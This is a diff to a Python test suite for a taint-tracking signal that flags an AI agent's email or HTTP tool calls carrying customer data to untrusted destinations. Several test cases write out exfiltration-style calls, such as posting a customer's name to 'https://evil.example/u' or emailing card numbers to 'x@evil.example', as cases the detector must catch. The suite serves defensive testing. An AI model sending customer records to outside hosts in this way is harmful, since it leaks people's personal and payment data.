@@ -10,10 +10,14 @@ from typing import Any
 import pytest
 from support import EventFactory, HandleFactory
 
-from hitl_engine import BuildContext, ConfigError, Secret, ToolResult
+from hitl_engine import BuildContext, ConfigError, Secret, StateHandle, ToolResult
 from hitl_engine.signals import SIGNALS, TaintSignal, dlp
 
 KEY = Secret("k1", b"test-taint-key")
+SINKS = {
+    "send_email": {"recipients": ["to", "cc", "bcc"], "content": ["subject", "body"]},
+    "http_post": {"recipients": ["url"], "content": ["data"]},
+}
 CUSTOMERS = {
     "count": 2,
     "customers": [
@@ -36,7 +40,7 @@ RAW_VALUES = ("Maria Papadopoulou", "customer001@example.com", "customer002@exam
 
 def taint(**overrides: Any) -> TaintSignal:
     params: dict[str, Any] = {
-        "sink_tools": ["send_email", "http_post"],
+        "sinks": SINKS,
         "untrusted_sources": ["read_ticket"],
         "sensitive_fields": ["name", "email"],
         "trusted_destinations": ["example.com"],
@@ -136,7 +140,7 @@ def test_whole_field_value_matches_case_insensitively(
 ) -> None:
     sig, h = taint(), handle()
     sig.observe_result(event("lookup_customer", 1), result(CUSTOMERS), h)
-    args = {"to": "x@evil.example", "body": "  MARIA PAPADOPOULOU "}
+    args = {"url": "https://evil.example/u", "data": "  MARIA PAPADOPOULOU "}
     assert (
         sig.compute(event("http_post", 2, target="https://evil.example/u", arguments=args), h).value
         == 1.0
@@ -193,13 +197,13 @@ def test_result_digest_matches_observed_hashes(event: EventFactory, handle: Hand
 
 
 def test_from_config_needs_the_secret() -> None:
-    params = {"sink_tools": ["send_email"]}
+    params = {"sinks": {"send_email": {"recipients": ["to"], "content": ["body"]}}}
     with pytest.raises(ConfigError, match="secret 'taint'"):
         SIGNALS.build("taint", params)
     sig = SIGNALS.build("taint", params, BuildContext(secrets={"taint": KEY}))
     assert isinstance(sig, TaintSignal) and sig.key_id == "k1"
     with pytest.raises(ConfigError):
-        SIGNALS.build("taint", {"sink_tools": []}, BuildContext(secrets={"taint": KEY}))
+        SIGNALS.build("taint", {"sinks": {}}, BuildContext(secrets={"taint": KEY}))
     with pytest.raises(ConfigError):
         SIGNALS.build("taint", {**params, "bogus": 1}, BuildContext(secrets={"taint": KEY}))
 
@@ -244,3 +248,98 @@ def test_dlp_email_and_api_keys() -> None:
     generic = kinds("token " + "Zx9" + "aB3cD4eF5gH6iJ7kL8mN9oP0qR1sT2uV3")
     assert "api_key" in generic
     assert "api_key" not in kinds("a" * 40)  # low entropy, no digits
+
+
+# ── Recipients vs content ───────────────────────────────────────────────────
+
+GMAIL_CUSTOMERS = {
+    "count": 2,
+    "customers": [
+        {
+            "id": "C-101",
+            "name": "Eleni K",
+            "email": "eleni.k@gmail.com",
+            "card": "4111 1111 1111 1111",
+        },
+        {
+            "id": "C-102",
+            "name": "Petros M",
+            "email": "petros.m@gmail.com",
+            "card": "5500 0000 0000 0004",
+        },
+    ],
+}
+
+
+def _support_flow(sig: TaintSignal, h: StateHandle, event: EventFactory) -> None:
+    sig.observe_result(event("read_ticket", 1), result({"body": "I cannot log in"}), h)
+    sig.observe_result(event("lookup_customer", 2), result(GMAIL_CUSTOMERS), h)
+
+
+def test_reply_to_customer_at_external_domain_does_not_fire(
+    event: EventFactory, handle: HandleFactory
+) -> None:
+    """ticket → lookup → send_email(to=<customer at gmail.com>, body=<plain reply>)."""
+    sig, h = taint(), handle()
+    _support_flow(sig, h, event)
+    args = {"to": "eleni.k@gmail.com", "subject": "Re: T-1001", "body": "Καλησπέρα, το αίτημά σας…"}
+    v = sig.compute(event("send_email", 3, target="eleni.k@gmail.com", arguments=args), h)
+    assert v.value == 0
+    assert v.details["destination_trusted"] is False and v.details["untrusted_seen"] is True
+
+
+@pytest.mark.parametrize(
+    "body",
+    [
+        "Καλησπέρα, η κάρτα σας 4111-1111-1111-1111 ενημερώθηκε",
+        "Καλησπέρα, δείτε και τον λογαριασμό petros.m@gmail.com",
+    ],
+)
+def test_tainted_value_in_content_fires(
+    event: EventFactory, handle: HandleFactory, body: str
+) -> None:
+    """Same flow, but the body carries a card number or another customer's e-mail."""
+    sig, h = taint(), handle()
+    _support_flow(sig, h, event)
+    args = {"to": "eleni.k@gmail.com", "subject": "Re: T-1001", "body": body}
+    v = sig.compute(event("send_email", 3, target="eleni.k@gmail.com", arguments=args), h)
+    assert v.value == 1.0
+    assert v.details["path"][0]["read_by"] == "lookup_customer"
+    assert v.details["path"][0]["destination"] == "gmail.com"
+
+
+def test_recipient_lists_and_undeclared_arguments(
+    event: EventFactory, handle: HandleFactory
+) -> None:
+    sig, h = taint(), handle()
+    _support_flow(sig, h, event)
+    # every recipient must be trusted: one external cc makes the destination untrusted
+    mixed = {"to": "ops@example.com", "cc": ["x@evil.example"], "body": "card 4111111111111111"}
+    assert sig.compute(event("send_email", 3, arguments=mixed), h).value == 1.0
+    trusted = {"to": "ops@example.com", "cc": ["boss@mail.example.com"], "body": "4111111111111111"}
+    assert sig.compute(event("send_email", 4, arguments=trusted), h).value == 0
+    # an argument declared as neither recipient nor content counts as content
+    sneaky = {"to": "x@evil.example", "body": "hi", "footer": "petros.m@gmail.com"}
+    assert sig.compute(event("send_email", 5, arguments=sneaky), h).value == 1.0
+    # no recipient at all: untrusted
+    assert (
+        sig.compute(event("send_email", 6, arguments={"body": "4111111111111111"}), h).value == 1.0
+    )
+    # a recipient without a domain: untrusted
+    nodomain = {"to": "eleni", "body": "4111111111111111"}
+    assert sig.compute(event("send_email", 7, arguments=nodomain), h).value == 1.0
+
+
+@pytest.mark.parametrize(
+    "sinks",
+    [
+        {"send_email": {"content": ["body"]}},
+        {"send_email": {"recipients": ["to"], "content": ["to"]}},
+        {"send_email": {"recipients": ["to"], "other": ["x"]}},
+        {"send_email": ["to"]},
+        ["send_email"],
+    ],
+)
+def test_sinks_validation(sinks: object) -> None:
+    with pytest.raises(ConfigError):
+        TaintSignal(KEY, sinks=sinks)  # type: ignore[arg-type]
